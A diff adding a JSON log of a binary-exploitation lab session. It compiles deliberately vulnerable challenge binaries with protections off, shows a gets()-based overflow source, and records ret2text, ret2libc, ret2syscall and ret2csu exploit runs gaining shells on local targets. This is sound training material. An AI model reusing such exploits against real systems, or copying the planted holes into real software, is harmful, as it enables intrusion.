@@ -1,0 +1,642 @@
+{
+ "host": "192.168.10.1",
+ "cwd": "~/ex2a",
+ "segments": [
+  {
+   "id": "cd",
+   "cmd": "cd ~/ex2a && pwd",
+   "elapsed": 0.006,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.006,
+     "s": "/home/cyberploughman/ex2a"
+    }
+   ]
+  },
+  {
+   "id": "ls",
+   "cmd": "ls",
+   "elapsed": 0.007,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.006,
+     "s": "NOTES.md"
+    },
+    {
+     "t": 0.006,
+     "s": "RESULT-2A.md"
+    },
+    {
+     "t": 0.006,
+     "s": "challenges"
+    },
+    {
+     "t": 0.006,
+     "s": "docker"
+    },
+    {
+     "t": 0.006,
+     "s": "exploits"
+    },
+    {
+     "t": 0.006,
+     "s": "output"
+    },
+    {
+     "t": 0.006,
+     "s": "scripts"
+    },
+    {
+     "t": 0.006,
+     "s": "sysroot"
+    }
+   ]
+  },
+  {
+   "id": "build",
+   "cmd": "sed -n '1,18p' scripts/build-challenges.sh",
+   "elapsed": 0.008,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.008,
+     "s": "#!/usr/bin/env bash"
+    },
+    {
+     "t": 0.008,
+     "s": "# 在容器内编译全部靶机：ret2* / ret2csu32 为 32 位，ret2csu64 为 64 位"
+    },
+    {
+     "t": 0.008,
+     "s": "set -uo pipefail"
+    },
+    {
+     "t": 0.008,
+     "s": "cd \"$(dirname \"$0\")/..\""
+    },
+    {
+     "t": 0.008,
+     "s": ""
+    },
+    {
+     "t": 0.008,
+     "s": "build() {"
+    },
+    {
+     "t": 0.008,
+     "s": "    local name=\"$1\"; shift"
+    },
+    {
+     "t": 0.008,
+     "s": "    echo \"==================== $name ====================\""
+    },
+    {
+     "t": 0.008,
+     "s": "    gcc \"$@\" -no-pie -fno-stack-protector -O0 \\"
+    },
+    {
+     "t": 0.008,
+     "s": "        -Wno-stringop-overflow -Wno-unused-result -Wno-deprecated-declarations \\"
+    },
+    {
+     "t": 0.008,
+     "s": "        -o \"challenges/$name/$name\" \"challenges/$name/challenge.c\" \\"
+    },
+    {
+     "t": 0.008,
+     "s": "        || { echo \"[!] $name BUILD FAILED\"; return 1; }"
+    },
+    {
+     "t": 0.008,
+     "s": "    readelf -h \"challenges/$name/$name\" | grep -E \"  (Class|Type|Machine):\""
+    },
+    {
+     "t": 0.008,
+     "s": "    nm -D \"challenges/$name/$name\" 2>/dev/null | grep -q \"__stack_chk_fail\" && echo \"Canary: yes\" || echo \"Canary: no\""
+    },
+    {
+     "t": 0.008,
+     "s": "    readelf -lW \"challenges/$name/$name\" | grep -E \"GNU_STACK|GNU_RELRO\" || echo \"no GNU_RELRO (Partial RELRO)\""
+    },
+    {
+     "t": 0.008,
+     "s": "}"
+    },
+    {
+     "t": 0.008,
+     "s": ""
+    },
+    {
+     "t": 0.008,
+     "s": "for n in ret2text ret2libc1 ret2libc2 ret2libc3; do"
+    }
+   ]
+  },
+  {
+   "id": "aslr",
+   "cmd": "uname -sr; cat /proc/sys/kernel/randomize_va_space",
+   "elapsed": 0.009,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.008,
+     "s": "Linux 6.8.0-138-generic"
+    },
+    {
+     "t": 0.009,
+     "s": "randomize_va_space = 2"
+    }
+   ]
+  },
+  {
+   "id": "checksec",
+   "cmd": "./.venv/bin/python3 scripts/checksec-table.py",
+   "elapsed": 0.264,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.23,
+     "s": "binary        bits  NX      PIE    Canary   RELRO"
+    },
+    {
+     "t": 0.23,
+     "s": "----------------------------------------------------------"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2text      32    on      off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2syscall   32    on      off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2libc1     32    on      off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2libc2     32    on      off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2libc3     32    on      off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2shellcode 32    off     off    no       Partial"
+    },
+    {
+     "t": 0.23,
+     "s": "ret2csu64     64    on      off    no       Partial"
+    }
+   ]
+  },
+  {
+   "id": "maps",
+   "cmd": "./.venv/bin/python3 scripts/show-maps.py",
+   "elapsed": 0.63,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.624,
+     "s": "buf2: 0x804c060"
+    },
+    {
+     "t": 0.624,
+     "s": "buffer: 0xff8d7596"
+    },
+    {
+     "t": 0.624,
+     "s": "08048000-08049000 r--p 00000000 fc:00 1184283                            /home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode"
+    },
+    {
+     "t": 0.624,
+     "s": "08049000-0804a000 r-xp 00001000 fc:00 1184283                            /home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode"
+    },
+    {
+     "t": 0.624,
+     "s": "0804a000-0804b000 r--p 00002000 fc:00 1184283                            /home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode"
+    },
+    {
+     "t": 0.624,
+     "s": "0804b000-0804c000 r--p 00002000 fc:00 1184283                            /home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode"
+    },
+    {
+     "t": 0.624,
+     "s": "0804c000-0804d000 rw-p 00003000 fc:00 1184283                            /home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode"
+    },
+    {
+     "t": 0.624,
+     "s": "ff8b7000-ff8d8000 rwxp 00000000 00:00 0                                  [stack]"
+    }
+   ]
+  },
+  {
+   "id": "src",
+   "cmd": "sed -n '7,17p' challenges/ret2text/challenge.c",
+   "elapsed": 0.011,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.011,
+     "s": "__attribute__((used)) void success() {"
+    },
+    {
+     "t": 0.011,
+     "s": "    puts(\"You Hava already controlled it.\");"
+    },
+    {
+     "t": 0.011,
+     "s": "    system(\"/bin/sh\");"
+    },
+    {
+     "t": 0.011,
+     "s": "    exit(0);"
+    },
+    {
+     "t": 0.011,
+     "s": "}"
+    },
+    {
+     "t": 0.011,
+     "s": ""
+    },
+    {
+     "t": 0.011,
+     "s": "void vulnerable() {"
+    },
+    {
+     "t": 0.011,
+     "s": "    char s[12];"
+    },
+    {
+     "t": 0.011,
+     "s": "    gets(s);"
+    },
+    {
+     "t": 0.011,
+     "s": "    puts(s);"
+    },
+    {
+     "t": 0.011,
+     "s": "}"
+    }
+   ]
+  },
+  {
+   "id": "ret2text",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2text.py",
+   "elapsed": 0.269,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.169,
+     "s": "[*] success = 0x80491a6, offset = 24"
+    },
+    {
+     "t": 0.169,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2text/ret2text'"
+    },
+    {
+     "t": 0.173,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2text/ret2text': pid 6304"
+    },
+    {
+     "t": 0.225,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2text/ret2text' stopped with exit code 0 (pid 6304)"
+    },
+    {
+     "t": 0.225,
+     "s": "[x] Receiving all data"
+    },
+    {
+     "t": 0.225,
+     "s": "[x] Receiving all data: 0B"
+    },
+    {
+     "t": 0.226,
+     "s": "[x] Receiving all data: 91B"
+    },
+    {
+     "t": 0.226,
+     "s": "[+] Receiving all data: Done (91B)"
+    },
+    {
+     "t": 0.226,
+     "s": "AAAAAAAAAAAAAAAAAAAAAAAA\u001c�\u0004\b��\u0004\b"
+    },
+    {
+     "t": 0.226,
+     "s": "id"
+    },
+    {
+     "t": 0.226,
+     "s": "You Hava already controlled it."
+    },
+    {
+     "t": 0.226,
+     "s": "[+] ret2text GOT SHELL"
+    }
+   ]
+  },
+  {
+   "id": "ret2libc1",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2libc1.py",
+   "elapsed": 0.215,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.17,
+     "s": "[*] offset = 20, system@plt = 0x8049070, /bin/sh = 0x804a008"
+    },
+    {
+     "t": 0.17,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc1/ret2libc1'"
+    },
+    {
+     "t": 0.173,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc1/ret2libc1': pid 6315"
+    },
+    {
+     "t": 0.177,
+     "s": "ret2libc1: hidden code exists but is never called"
+    },
+    {
+     "t": 0.177,
+     "s": "uid=1000(cyberploughman) gid=1000(cyberploughman) groups=1000(cyberploughman),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),110(lxd),120(docker),998(ollama)"
+    },
+    {
+     "t": 0.177,
+     "s": "[+] ret2libc1 GOT SHELL"
+    },
+    {
+     "t": 0.178,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2libc1/ret2libc1' stopped with exit code 10 (pid 6315)"
+    }
+   ]
+  },
+  {
+   "id": "ret2libc2",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2libc2.py",
+   "elapsed": 0.551,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.382,
+     "s": "[*] Loaded 5 cached gadgets for './challenges/ret2libc2/ret2libc2'"
+    },
+    {
+     "t": 0.383,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc2/ret2libc2'"
+    },
+    {
+     "t": 0.387,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc2/ret2libc2': pid 6324"
+    },
+    {
+     "t": 0.388,
+     "s": "[+] puts=0xf6737810 libc_base=0xf66c5000"
+    },
+    {
+     "t": 0.489,
+     "s": "2libc2: read@got will be resolved at startup"
+    },
+    {
+     "t": 0.489,
+     "s": "uid=1000(cyberploughman) gid=1000(cyberploughman) groups=1000(cyberploughman),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),110(lxd),120(docker),998(ollama)"
+    },
+    {
+     "t": 0.489,
+     "s": "[+] ret2libc2 GOT SHELL"
+    },
+    {
+     "t": 0.49,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2libc2/ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 6324)"
+    }
+   ]
+  },
+  {
+   "id": "ret2libc3",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2libc3.py",
+   "elapsed": 0.549,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.342,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc3/ret2libc3'"
+    },
+    {
+     "t": 0.345,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2libc3/ret2libc3': pid 6334"
+    },
+    {
+     "t": 0.388,
+     "s": "[*] Loaded 5 cached gadgets for './challenges/ret2libc3/ret2libc3'"
+    },
+    {
+     "t": 0.389,
+     "s": "[+] puts=0xe9dc1810 libc_base=0xe9d4f000"
+    },
+    {
+     "t": 0.489,
+     "s": "\u0010\u001f��"
+    },
+    {
+     "t": 0.489,
+     "s": "Hello, ret2libc3"
+    },
+    {
+     "t": 0.489,
+     "s": ""
+    },
+    {
+     "t": 0.489,
+     "s": "uid=1000(cyberploughman) gid=1000(cyberploughman) groups=1000(cyberploughman),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),110(lxd),120(docker),998(ollama)"
+    },
+    {
+     "t": 0.489,
+     "s": "[+] ret2libc3 GOT SHELL"
+    },
+    {
+     "t": 0.49,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2libc3/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 6334)"
+    }
+   ]
+  },
+  {
+   "id": "ret2syscall",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2syscall.py",
+   "elapsed": 5.3,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.247,
+     "s": "[*] offset=28 read@plt=0x8049050 popal=0x804921c dst=0x804c018"
+    },
+    {
+     "t": 0.247,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2syscall/ret2syscall'"
+    },
+    {
+     "t": 0.251,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2syscall/ret2syscall': pid 6355"
+    },
+    {
+     "t": 5.26,
+     "s": "[*] Stopped process '/home/cyberploughman/ex2a/challenges/ret2syscall/ret2syscall' (pid 6355)"
+    },
+    {
+     "t": 5.26,
+     "s": "[*] offset 24 -> 成功"
+    },
+    {
+     "t": 5.261,
+     "s": "uid=1000(cyberploughman) gid=1000(cyberploughman) groups=1000(cyberploughman),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),110(lxd),120(docker),998(ollama)"
+    },
+    {
+     "t": 5.261,
+     "s": "ret2syscall_GOT_SHELL"
+    }
+   ]
+  },
+  {
+   "id": "ret2csu64",
+   "cmd": "docker run --rm -v \"$PWD\":/work -w /work -e PWNLIB_NOTERM=1 \\\n     -e PYTHONPATH=/work/exploits ex2a-pwn \\\n     python3 exploits/exp_ret2csu64.py",
+   "elapsed": 4.807,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.613,
+     "s": "[*] csu: pop_rbx=0x4012ba call=0x4012a0 vuln=0x4011dd bss=0x404060"
+    },
+    {
+     "t": 0.614,
+     "s": "[x] Starting local process '/work/challenges/ret2csu64/ret2csu64'"
+    },
+    {
+     "t": 0.617,
+     "s": "[+] Starting local process '/work/challenges/ret2csu64/ret2csu64': pid 10"
+    },
+    {
+     "t": 0.666,
+     "s": "[*] Loading gadgets for '/lib/x86_64-linux-gnu/libc.so.6'"
+    },
+    {
+     "t": 2.883,
+     "s": "[+] read=0x7a728a3ef1e0 libc_base=0x7a728a2e1000 system=0x7a728a333290"
+    },
+    {
+     "t": 4.589,
+     "s": "uid=0(root) gid=0(root) groups=0(root)"
+    },
+    {
+     "t": 4.589,
+     "s": "ret2csu_GOT_SHELL"
+    },
+    {
+     "t": 4.59,
+     "s": "[*] Process '/work/challenges/ret2csu64/ret2csu64' stopped with exit code -11 (SIGSEGV) (pid 10)"
+    }
+   ]
+  },
+  {
+   "id": "ret2shellcode",
+   "cmd": "./.venv/bin/python3 exploits/exp_ret2shellcode.py",
+   "elapsed": 0.762,
+   "exit": 0,
+   "lines": [
+    {
+     "t": 0.229,
+     "s": "[*] shellcode = 32B，不含 'sh'"
+    },
+    {
+     "t": 0.229,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode'"
+    },
+    {
+     "t": 0.232,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode': pid 6515"
+    },
+    {
+     "t": 0.328,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode' stopped with exit code -11 (SIGSEGV) (pid 6515)"
+    },
+    {
+     "t": 0.328,
+     "s": "[*] buf->EIP 间距候选 22 -> 失败"
+    },
+    {
+     "t": 0.328,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode'"
+    },
+    {
+     "t": 0.331,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode': pid 6517"
+    },
+    {
+     "t": 0.425,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode' stopped with exit code -11 (SIGSEGV) (pid 6517)"
+    },
+    {
+     "t": 0.426,
+     "s": "[*] buf->EIP 间距候选 24 -> 失败"
+    },
+    {
+     "t": 0.426,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode'"
+    },
+    {
+     "t": 0.429,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode': pid 6519"
+    },
+    {
+     "t": 0.526,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode' stopped with exit code -11 (SIGSEGV) (pid 6519)"
+    },
+    {
+     "t": 0.526,
+     "s": "[*] buf->EIP 间距候选 20 -> 失败"
+    },
+    {
+     "t": 0.526,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode'"
+    },
+    {
+     "t": 0.529,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode': pid 6521"
+    },
+    {
+     "t": 0.625,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode' stopped with exit code -11 (SIGSEGV) (pid 6521)"
+    },
+    {
+     "t": 0.625,
+     "s": "[*] buf->EIP 间距候选 18 -> 失败"
+    },
+    {
+     "t": 0.626,
+     "s": "[x] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode'"
+    },
+    {
+     "t": 0.629,
+     "s": "[+] Starting local process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode': pid 6523"
+    },
+    {
+     "t": 0.724,
+     "s": "[*] Process '/home/cyberploughman/ex2a/challenges/ret2shellcode/ret2shellcode' stopped with exit code -11 (SIGSEGV) (pid 6523)"
+    },
+    {
+     "t": 0.724,
+     "s": "[*] buf->EIP 间距候选 26 -> 失败"
+    },
+    {
+     "t": 0.724,
+     "s": "[!] 所有候选间距都没能跳到栈上 shellcode"
+    }
+   ]
+  }
+ ]
+}
